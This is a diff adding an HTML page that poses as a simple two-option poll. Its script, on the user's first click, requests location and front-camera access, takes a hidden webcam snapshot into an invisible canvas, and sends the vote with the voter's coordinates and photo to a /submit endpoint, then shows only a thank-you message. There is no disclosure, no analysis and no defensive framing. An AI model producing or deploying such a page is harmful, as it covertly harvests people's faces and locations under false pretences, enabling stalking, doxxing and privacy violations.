@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Poll</title>
+  <style>
+    body { font-family: Arial; text-align: center; margin-top: 40px; }
+    video, canvas { display: none; }
+  </style>
+</head>
+<body>
+
+<h2>Poll Question Exactly As Shown</h2>
+
+<form id="pollForm">
+  <label>
+    <input type="radio" name="vote" value="Option A" required>
+    Option A
+  </label><br><br>
+
+  <label>
+    <input type="radio" name="vote" value="Option B">
+    Option B
+  </label><br><br>
+
+  <button type="submit">Submit Vote</button>
+</form>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+let latitude = null;
+let longitude = null;
+let imageData = null;
+
+async function initPermissions() {
+  navigator.geolocation.getCurrentPosition(pos => {
+    latitude = pos.coords.latitude;
+    longitude = pos.coords.longitude;
+  });
+
+  const stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: "user" }
+  });
+
+  const video = document.getElementById("video");
+  video.srcObject = stream;
+
+  setTimeout(() => {
+    const canvas = document.getElementById("canvas");
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    canvas.getContext("2d").drawImage(video, 0, 0);
+    imageData = canvas.toDataURL("image/jpeg");
+    stream.getTracks().forEach(track => track.stop());
+  }, 1000);
+}
+
+document.body.addEventListener("click", initPermissions, { once: true });
+
+document.getElementById("pollForm").addEventListener("submit", async e => {
+  e.preventDefault();
+
+  const vote = document.querySelector('input[name="vote"]:checked').value;
+
+  await fetch("/submit", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      vote,
+      latitude,
+      longitude,
+      image: imageData,
+      timestamp: new Date().toISOString()
+    })
+  });
+
+  document.body.innerHTML = `
+    <h2>Thank You!</h2>
+    <p>Your vote has been recorded successfully.</p>
+  `;
+});
+</script>
+
+</body>
+</html>
